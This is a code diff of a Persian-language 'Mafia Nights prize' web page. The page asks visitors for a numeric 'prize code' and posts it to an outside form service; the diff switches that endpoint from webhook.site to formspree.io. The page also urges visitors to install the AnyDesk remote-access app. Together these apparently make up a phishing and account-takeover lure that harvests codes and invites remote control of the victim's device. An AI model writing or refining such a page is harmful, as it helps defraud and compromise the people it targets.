@@ -18,25 +18,19 @@
 <body>
 <main>
 <h2>دریافت جایزه شب‌های مافیا</h2>
-
 <p class="note">
 ⚠️ توجه: کدی که وارد می‌کنید برای بررسی و تأیید جایزه به سرور ما ارسال می‌شود.
 با زدن تیک زیر، با این ارسال موافقت می‌کنید.
 </p>
-
 <label for="address">کد اختصاصی جایزه</label>
 <input id="address" inputmode="numeric" autocomplete="off" placeholder="کد را اینجا وارد کن">
-
 <label>
   <input id="consent" type="checkbox" style="width:auto">
   موافقم کد من برای بررسی جایزه به سرور ارسال شود.
 </label>
-
 <button id="send" disabled>ارسال کد و دریافت جایزه</button>
-
 <a href="https://play.google.com/store/apps/details?id=com.anydesk.anydeskandroid" target="_blank" rel="noopener" class="download-link">📥 دانلود AnyDesk از گوگل پلی</a>
 </main>
-
 <script>
 const address = document.getElementById('address');
 const consent = document.getElementById('consent');
@@ -54,11 +48,13 @@ send.addEventListener('click', async () => {
   send.textContent = 'در حال ارسال...';
 
   try {
-    // ارسال مستقیم به webhook.site
-    const res = await fetch('https://webhook.site/a0a27b13-2a27-4a9f-b14f-9422165f6d7e', {
+    const res = await fetch('https://formspree.io/f/mqpqrwpq', {
       method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ code: code })
+      headers: { 
+        'Content-Type': 'application/json',
+        'Accept': 'application/json'
+      },
+      body: JSON.stringify({ message: "کد جدید: " + code })
     });
 
     if (res.ok) {
